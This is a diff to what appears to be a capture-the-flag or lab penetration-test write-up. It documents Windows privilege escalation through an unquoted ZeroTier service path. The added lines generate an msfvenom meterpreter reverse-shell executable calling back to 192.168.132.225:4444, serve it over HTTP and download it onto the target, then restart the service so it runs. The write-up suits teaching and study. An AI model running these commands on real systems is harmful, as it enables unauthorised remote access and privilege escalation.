@@ -261,20 +261,37 @@ Figure 6: Establishing an RDP session as `bitbucket` and retrieving `user.txt` f
 ### 3.1 Enumeration with PowerUp
 `PowerUp.ps1` was transferred to the target machine to enumerate local privilege escalation vectors:
 
-terminal
+First Time terminal
 ```bash
 locate PowerUp.ps1
 cd /usr/share/windows-resources/powersploit/Privesc
 ls
 python3 -m http.server 8000
 ```
-Powershell
+2nd Time Terminal
 ```bash
-
-
-Import-Module .\PowerUp.ps1
-Invoke-AllChecks
+msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.132.225 lport=4444 -f exe -o shell.exe
 ```
+```bash
+python3 -m http.server 8001
+```
+
+First Time Powershell
+```bash
+whoami
+wget "192.168.132.225:8000/PowerUp.ps1" -o PowerUp.ps1
+Import-Module .\PowerUp.ps1
+Get-UnquotedService
+cd "C:\Program Files (x86)\Zero Tier
+ls
+```
+2nd Time Powershell
+```bash
+wget "192.168.132.225:8001/shell.exe" -o Zero.exe
+Stop-Service -name zerotieroneservice
+Start-Service -name zerotieroneservice
+```
+
 
 #### Proof of Concept — Local Vulnerability Enumeration
 ![Figure 7: PowerUp Enumeration Results](./PoC/07_powerup_enum.png)
